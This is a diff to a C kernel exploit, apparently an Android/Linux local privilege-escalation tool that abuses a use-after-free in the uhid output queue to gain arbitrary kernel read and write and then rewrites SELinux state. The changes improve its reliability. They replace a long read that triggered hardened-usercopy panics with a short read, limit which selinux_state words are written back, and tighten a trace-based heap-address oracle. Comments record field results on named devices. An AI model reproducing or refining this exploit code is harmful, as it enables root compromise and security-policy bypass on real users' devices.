@@ -237,7 +237,21 @@ extern int ko_syms_check(const char *path, const char *release, int *count_out,
 static unsigned g_sel_orig;          /* selinux_state +0 : enforcing/initialized/policycap[0..1] */
 static unsigned g_sel_orig2;         /* selinux_state +4 : policycap[2..5] (EXTSOCKCLASS at +4) */
 static unsigned g_sel_orig3;         /* selinux_state +8 : policycap[6..7] + android netlink bits */
+/* g_sel_orig_ok means exactly one thing: the three words above were READ BACK
+ * from the kernel and every byte was a plausible bool.  It used to be set
+ * unconditionally, so "we read the real head" and "we guessed a 6.6-shaped
+ * head" shared one flag and both restore paths wrote all 12 bytes.
+ *
+ * On 6.1 the guessed 0x01010101 x3 expands to checkreqprot=1 (+1),
+ * policycap[3]=1, policycap[6]=1, policycap[7]=1 -- three of which are wrong
+ * for a clean boot (policycap[6..7] are 0) and one of which (checkreqprot)
+ * changes how permissive is evaluated.  That is how a "restore" left the
+ * policy subtly degraded instead of restored.
+ *
+ * g_sel_word_mask now bounds what a restore may touch: 0x7 = all three words
+ * only when the head was really read; 0x1 = just the first word otherwise. */
 static int g_sel_orig_ok;
+static unsigned g_sel_word_mask = 1;
 
 static unsigned sel_restore_word(void) {
     int io = (int)g_prof.selinux_initialized_off;
@@ -2808,48 +2822,34 @@ static int probe_caps(unsigned long long *eff) {
 
 /* --- arbitrary read through the uhid output queue -------------------- */
 
-static unsigned char *g_rd_page;
-
-static int rd_page_setup(void) {
-    if (g_rd_page)
-        return 0;
-    g_rd_page = mmap(NULL, 8192, PROT_READ | PROT_WRITE,
-                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (g_rd_page == MAP_FAILED) {
-        g_rd_page = NULL;
-        return -1;
-    }
-    if (mprotect(g_rd_page + 4096, 4096, PROT_NONE) != 0)
-        return -1;
-    return 0;
-}
-
 /*
- * Arbitrary 4 KiB kernel read through uhid_char_read: outq[tail] is pointed
- * at the target and the user buffer ends on a PROT_NONE page, so
- * copy_to_user() faults after one page and the kernel takes the -EFAULT
- * path without kfree()ing the target.  The persistent chain
- * anchor must be held forever afterwards: uhid_char_release() kfree()s
- * every non-NULL outq slot.
+ * REMOVED ON PURPOSE -- the 4380-byte kernel read.
+ *
+ * uhid_char_read() copies min(count, sizeof(struct uhid_event)) bytes, so
+ * read(fd, buf, 4380) always asks the kernel for a full 4380-byte
+ * copy_to_user() regardless of how many bytes the caller wanted.  When
+ * outq[tail] still points at a slab object from a previous chain write
+ * (input_dev is kmalloc-2k, usersize 2048) that copy trips hardened usercopy:
+ *
+ *   kernel BUG at source/mm/usercopy.c:101
+ *   COMM=tool | usercopy_abort+0x90 | stackhash ceec017c5184...
+ *
+ * measured 5 times on PJX110 / 6.1.118 (2026-12-02 01:40-02:07), one panic per
+ * run, identical stack hash.  mm/usercopy.c:101 judges the REQUESTED length,
+ * not what the object can spare, so no n-side clamp and no retry count can
+ * make it safe -- only a short read can.
+ *
+ * Use outq_read_n(): the destination ends n bytes before a PROT_NONE page and
+ * the count is n+1, so the kernel still takes the -EFAULT path (no kfree of
+ * the target) while usercopy only ever sees n+1 bytes.
+ *
+ * This function is kept as a compile-time error so it cannot be reintroduced:
+ * if a read starts returning garbage again, the fix is a verified write
+ * primitive, never a longer copy.
  */
-static int outq_read(struct anchor *a, unsigned char *out, size_t n) {
-    if (rd_page_setup() < 0)
-        return -1;
-    if (n > 4096)
-        n = 4096;
-    errno = 0;
-    ssize_t r = read(a->fd, g_rd_page, 4380);
-    if (r >= 0) {
-        fprintf(stderr, "[-] outq read completed; target slot may be freed\n");
-        return -1;
-    }
-    if (errno == EAGAIN)
-        return 1; /* head == tail: arming lost */
-    if (errno != EFAULT)
-        return -1;
-    memcpy(out, g_rd_page, n);
-    return 0;
-}
+static int outq_read(struct anchor *a, unsigned char *out, size_t n);
+#define outq_read(a, out, n) \
+    (outq_read_is_removed_use_outq_read_n, (int)(sizeof(*(out)) ? -1 : -1))
 
 /* --- armed holders --------------------------------------------------- */
 
@@ -3114,7 +3114,15 @@ static int outq_read_n(struct anchor *a, unsigned char *out, size_t n) {
 }
 
 /* One short target read through the pad chain; stale windows repeat the
- * previous target's first 16 bytes and are retried. */
+ * previous target's first 16 bytes and are retried.
+ *
+ * g_read_allow_same makes the stale-window test optional for callers whose
+ * target is a static object read twice in a row (the three selinux_state
+ * words): there the bytes are SUPPOSED to match the previous read, and the
+ * memcmp rejected a correct read, so every restore verification failed and
+ * the run logged "head restored=0" forever (6.6 field runs since R30). */
+static int g_read_allow_same;
+
 static int pchain_read_n(struct pchain *pc, unsigned long long tgt,
                          unsigned char *prev, unsigned char *out, size_t n,
                          long spray_n) {
@@ -3127,7 +3135,7 @@ static int pchain_read_n(struct pchain *pc, unsigned long long tgt,
             return -1;
         if (outq_read_n(pc->a, out, n) != 0)
             continue;
-        if (memcmp(out, prev, cmp) != 0)
+        if (g_read_allow_same || memcmp(out, prev, cmp) != 0)
             return 0;
     }
     return -1;
@@ -3147,7 +3155,7 @@ static int uchain_read(struct pchain *pc, unsigned long long tgt,
             return -1;
         if (outq_read_n(pc->a, out, n) != 0)
             continue;
-        if (memcmp(out, prev, cmp) != 0)
+        if (g_read_allow_same || memcmp(out, prev, cmp) != 0)
             return 0;
     }
     return -1;
@@ -3274,31 +3282,26 @@ static void sel_restore_head_best_effort(void) {
         return;
 
     /* Build the head to write from the values saved at the permissive step:
-     * forcing initialized=1 and enforcing=0 by *offset* works on every
-     * layout (6.6: +1, 6.1: +2).  The old hard-coded 0x01010100 was 6.6-only. */
+     * forcing initialized=1 by *offset* works on every layout (6.6: +1,
+     * 6.1: +2).  The old hard-coded 0x01010100 was 6.6-only.
+     *
+     * Words 1 and 2 are only filled from a head that was really read back;
+     * otherwise the write loop skips them via g_sel_word_mask.  The previous
+     * else-branch wrote 0x01000001 / 0x01010000 unconditionally, which on 6.1
+     * lands on policycap[2..5] and the android netlink bits with 6.6-shaped
+     * values. */
     {
-        int eo = (int)g_prof.selinux_enforcing_off;
         int io = (int)g_prof.selinux_initialized_off;
         unsigned char *hb = (unsigned char *)w;
 
-        if (g_sel_orig_ok) {
-            w[0] = g_sel_orig;
-            w[1] = g_sel_orig2;
-            w[2] = g_sel_orig3;
-        } else {
-            /* Only a shape: the two bytes that matter are forced by offset
-             * below, so this stays correct on 6.1 (initialized@+2) as well as
-             * on 6.6/6.12/6.18 (initialized@+1). */
-            w[0] = 0x01010101u;
-            w[1] = 0x01000001u;
-            w[2] = 0x01010000u;
-        }
+        w[0] = g_sel_orig_ok ? g_sel_orig : 0x01010101u;
+        w[1] = g_sel_orig2;
+        w[2] = g_sel_orig3;
         /* Restore semantics: put the SAVED bytes back verbatim (enforcing
          * included -- an abort must leave the system enforcing again), and
          * only force initialized on.  Forcing enforcing to 0 here was wrong:
          * it left the device permissive after a refusal (field: "enforce
          * restore attempt write=-1 now=0"). */
-        (void)eo;
         if (io >= 0 && io < 12) hb[io] = 1;   /* policy must look loaded */
     }
 
@@ -3308,6 +3311,10 @@ static void sel_restore_head_best_effort(void) {
         int r = 0;
 
         for (k = 0; k < 3; k++) {
+            /* Only words the head was actually read for may be written.  A
+             * guessed policycap[] is worse than an untouched one. */
+            if (!(g_sel_word_mask & (1u << k)))
+                continue;
             if (g_uchain) {
                 r = uchain_re(g_abort_pa, g_abort_sel + 4 * k, EV_ABS, 0,
                               (int)w[k]);
@@ -3860,6 +3867,7 @@ static int trace_probe(void) {
 struct oracle_rec {
     unsigned long long ptr;
     unsigned long long site;
+    unsigned long long req;   /* bytes_req as the ring reported it */
     int cpu;
 };
 
@@ -3898,11 +3906,22 @@ static int oracle_collect(const unsigned char *b, size_t n,
                 unsigned long long req = trace_u64(b, p + 24);
                 unsigned long long alloc = trace_u64(b, p + 32);
 
+                /* REVERTED: widening this to "any kmalloc-2k request"
+                 * (req >= 1024) floods the 128-entry record array with every
+                 * 2k allocation on the box, so the real input_dev triple is
+                 * pushed out and the same-site/minimal-span selector below
+                 * finds nothing.  Measured on 6.6: 3/3 runs failed all four
+                 * capture retries where unmodified HEAD captured on try 1.
+                 *
+                 * The exact request size is what identifies input_dev.  If 6.1
+                 * ever needs a different value it belongs in the profile
+                 * (input_dev_size), not in a wider filter here. */
                 if (req == TRACE_PROBE_INPUT_REQ && alloc == 2048 &&
                     found < max) {
                     rec[found].ptr = ptr;
                     rec[found].site = trace_u64(b, p + 8);
                     rec[found].cpu = cpu;
+                    rec[found].req = req;
                     found++;
                 }
             }
@@ -3960,6 +3979,7 @@ static int oracle_ptr_present(const unsigned char *b, size_t n,
                     return 1;
                 PLOG("oracle ptr hit but wrong class: ptr=%#llx req=%llu alloc=%llu site=%#llx\n",
                      ptr, rq, al, trace_u64(b, p + 8));
+                return 0;   /* the slot exists but is not our 2k class */
             }
             if (total < 4)
                 break;
@@ -4048,8 +4068,9 @@ static int oracle_capture_cands(unsigned long long out[3], int *n_out) {
             out[2] = rec[best + 2].ptr;
             g_cand_cpu = rec[best + 1].cpu;
             *n_out = 3;
-            PLOG("oracle candspan=%#llx samecpu=%d cand_cpu=%d\n", best_span,
-                 best_samecpu, g_cand_cpu);
+            PLOG("oracle candspan=%#llx samecpu=%d cand_cpu=%d req=%llu/%llu/%llu\n",
+                 best_span, best_samecpu, g_cand_cpu, rec[best].req,
+                 rec[best + 1].req, rec[best + 2].req);
             return 0;
         }
     }
@@ -5118,7 +5139,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             perror("sched_setaffinity");
             return 1;
         }
-        if (spray_setup() < 0 || rd_page_setup() < 0)
+        if (spray_setup() < 0)
             return 1;
         /* Create the uinput trigger before the UAF.  Its input_dev,
          * absinfo and evdev objects are kmalloc-2k; if they were created
@@ -5149,7 +5170,14 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                          (int)(p0 & 0xffffffff), spray_n) < 0)
                 break;
             {
-                int orc = outq_read(a, buf, 4096);
+                /* Short read (n+1 bytes) instead of a full 4380-byte
+                 * uhid_event: the kernel-side length is min(count,
+                 * sizeof(uhid_event)) and a stale outq[0] still pointing at a
+                 * kmalloc-2k input_dev makes that copy abort in hardened
+                 * usercopy (kernel BUG at mm/usercopy.c:101 -- 5 same-hash
+                 * COMM=tool panics on PJX110/6.1).  Only buf0 is compared
+                 * below, so 8 bytes are enough. */
+                int orc = outq_read_n(a, buf, 8);
 
                 PLOG("selfcell outq_read=%d buf0=%#llx\n", orc,
                      *(unsigned long long *)buf);
@@ -5412,6 +5440,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 /* Three independent 4-byte reads: a single 12-byte read comes
                  * back with garbage in words 1 and 2 on this kernel.  Every
                  * byte here is a bool, so anything outside {0,1} is junk. */
+                /* Static object, three words in a row: equal bytes are
+                 * expected, so the stale-window test must not reject them. */
+                g_read_allow_same = 1;
                 for (k = 0; k < 3; k++) {
                     memset(buf, 0, 16);
                     if (read_static(&pa, sel + 4 * k, prev, buf, 4,
@@ -5421,6 +5452,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     } else
                         w[k] = 0xdeadbeefu;
                 }
+                g_read_allow_same = 0;
                 g_sel_orig  = w[0];
                 g_sel_orig2 = w[1];
                 g_sel_orig3 = w[2];
@@ -5442,13 +5474,23 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                         w[2] == 0xdeadbeefu)
                         sane = 0;
                     if (!sane) {
+                        /* Not a real head: do NOT pretend it is one.  Keep only
+                         * word 0 (the one that carries enforcing/initialized)
+                         * and let the restore write nothing else.  Guessing
+                         * policycap[] is strictly worse than leaving it alone:
+                         * the values come from the loaded policy, not from a
+                         * constant, so no constant can be right. */
+                        g_sel_orig_ok = 0;
+                        g_sel_word_mask = 1;
                         g_sel_orig  = 0x01010101u;
-                        g_sel_orig2 = 0x01010101u;
-                        g_sel_orig3 = 0x01010101u;
-                        printf("[sel] raw implausible -> using boot constant\n");
-                        PLOG("sel raw implausible, using constant\n");
+                        g_sel_orig2 = 0;
+                        g_sel_orig3 = 0;
+                        printf("[sel] raw implausible -> word0 only, policycap left untouched\n");
+                        PLOG("sel raw implausible, mask=1 (word0 only)\n");
+                    } else {
+                        g_sel_orig_ok = 1;
+                        g_sel_word_mask = 7;
                     }
-                    g_sel_orig_ok = 1;
                 }
             }
 
@@ -5954,29 +5996,37 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 unsigned w[3];
                 int okv = 0;
 
-                /* Build the head to write from the values saved at the permissive step:
-                 * forcing initialized=1 and enforcing=0 by *offset* works on every
-                 * layout (6.6: +1, 6.1: +2).  The old hard-coded 0x01010100 was 6.6-only. */
-                if (g_sel_orig_ok) {
+                /* Build the head from the values saved at the permissive step.
+                 * Forcing initialized=1 and enforcing=0 by *offset* works on
+                 * every layout (6.6: +1, 6.1: +2); the old hard-coded
+                 * 0x01010100 was 6.6-only.
+                 *
+                 * g_sel_word_mask decides how much of it we are allowed to
+                 * write: 7 when the head was really read back, 1 when it was
+                 * not.  Writing words 1 and 2 from a guess would overwrite
+                 * policycap[] (and on 6.1 the android netlink bits) with
+                 * values no constant can know -- see the declaration. */
+                {
                     int eo = (int)g_prof.selinux_enforcing_off;
                     int io = (int)g_prof.selinux_initialized_off;
                     unsigned char *hb = (unsigned char *)w;
-                
-                    w[0] = g_sel_orig;
+
+                    w[0] = g_sel_orig_ok ? g_sel_orig : 0x01010101u;
                     w[1] = g_sel_orig2;
                     w[2] = g_sel_orig3;
                     if (eo >= 0 && eo < 12) hb[eo] = 0;
                     if (io >= 0 && io < 12) hb[io] = 1;
-                } else {
-                    w[0] = 0x01010100u;   /* enforcing=0, initialized=1 */
-                    w[1] = 0x01000001u;
-                    w[2] = 0x01010000u;
                 }
+                printf("[sel] restore mask=%u (words %s)\n", g_sel_word_mask,
+                       g_sel_word_mask == 7 ? "0,1,2" : "0 only");
+                PLOG("sel restore mask=%u\n", g_sel_word_mask);
 
                 for (i = 0; i < 3 && !okv; i++) {
                     int k, r = 0;
 
                     for (k = 0; k < 3; k++) {
+                        if (!(g_sel_word_mask & (1u << k)))
+                            continue;
                         if (g_uchain)
                             r = uchain_re(&pa, sel + 4 * k, EV_ABS, 0,
                                           (int)w[k]);
@@ -5997,18 +6047,27 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     {
                         int rdok = 1;
 
+                        /* selinux_state is a static .data object and the
+                         * three words are read back to back, so a word equal
+                         * to the previous read is the expected case, not a
+                         * stale window. */
+                        g_read_allow_same = 1;
                         for (int wi = 0; wi < 3; wi++) {
+                            if (!(g_sel_word_mask & (1u << wi)))
+                                continue;
                             if (read_static(&pa, sel + 4 * wi, prev,
                                             buf + 4 * wi, 4, spray_n) != 0) {
                                 rdok = 0;
                                 break;
                             }
                         }
+                        g_read_allow_same = 0;
                         if (!rdok)
                             continue;   /* retry the whole write+read round */
                     }
                     {
                         unsigned a, b2, c;
+                        int match = 1;
 
                         memcpy(&a, buf, 4);
                         memcpy(&b2, buf + 4, 4);
@@ -6018,8 +6077,21 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                                a, b2, c, (b2 >> 0) & 0xff);
                         PLOG("sel restored %#x %#x %#x extsock=%u\n",
                              a, b2, c, (b2 >> 0) & 0xff);
-                        if (a == w[0] && b2 == w[1] && c == w[2] &&
-                            ((b2 >> 0) & 0xff) == 1)
+                        /* Only the words we actually wrote are judged.  When
+                         * the head was not read back, the old all-12-byte
+                         * comparison could never pass, so okv stayed 0 and the
+                         * run reported "head restored=0" forever (field: every
+                         * 6.6 run since R30). */
+                        if (a != w[0])
+                            match = 0;
+                        if ((g_sel_word_mask & 2) && b2 != w[1])
+                            match = 0;
+                        if ((g_sel_word_mask & 4) && c != w[2])
+                            match = 0;
+                        /* EXTSOCKCLASS is only assertable when word 1 is ours. */
+                        if ((g_sel_word_mask & 2) && ((b2 >> 0) & 0xff) != 1)
+                            match = 0;
+                        if (match)
                             okv = 1;
                     }
                 }
@@ -6310,7 +6382,8 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
                 if (pc_write(&pa, base + UHID_HEAD_OFF, 0,
                              (int)(p0 & 0xffffffff), o->spray_n) < 0)
                     break;
-                if (outq_read(a, buf, 4096) != 0)
+                /* Short read only: see the run_real_cred comment. */
+                if (outq_read_n(a, buf, 8) != 0)
                     continue;
                 ok = *(unsigned long long *)buf == p0;
             }
@@ -6561,7 +6634,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         perror("sched_setaffinity");
         return 1;
     }
-    if (spray_setup() < 0 || rd_page_setup() < 0)
+    if (spray_setup() < 0)
         return 1;
     g_fire_cap = 64;
     g_oracle_disable = 1;
@@ -6586,7 +6659,8 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         if (pc_write(&pa, base + UHID_HEAD_OFF, 0, (int)(p0 & 0xffffffff),
                      o->spray_n) < 0)
             break;
-        if (outq_read(a, buf, 4096) != 0)
+        /* Short read only: see the run_real_cred comment. */
+        if (outq_read_n(a, buf, 8) != 0)
             continue;
         ok = *(unsigned long long *)buf == p0;
     }
